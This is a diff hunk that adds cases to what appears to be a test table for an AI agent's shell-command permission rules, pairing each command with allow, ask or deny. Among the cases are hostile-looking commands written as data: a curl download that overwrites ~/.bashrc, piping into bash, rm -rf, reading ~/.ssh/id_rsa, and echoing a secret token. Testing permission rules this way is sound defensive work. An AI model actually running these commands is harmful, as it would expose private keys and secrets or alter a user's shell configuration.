@@ -48,3 +48,17 @@ ask	curl -sS https://x/a -so ~/.bashrc
 ask	scripts/open-pr.sh main 'fix: x' /tmp/body.md
 allow	head -30 /home/u/pi-agent-config/skills/pstack/ticket/scripts/open-pr.sh
 ask	cd /tmp/w && /home/u/skills/pstack/ticket/scripts/open-pr.sh main t /tmp/b.md
+allow	git -C repo commit -m x
+allow	git --no-pager log --oneline
+ask	git -C repo push origin main
+ask	time timeout 30 git push
+allow	FOO=1 git status
+ask	cd /tmp && rm -rf x
+allow	echo hi && git commit -m x
+ask	echo hi | bash
+ask	python3 somescript.py
+ask	unknowncmd --frobnicate
+deny	cat ~/.ssh/id_rsa
+allow	cat ~/.ssh/id_rsa.pub
+ask	cat ~/.ssh/config
+deny	echo $MY_TOKEN
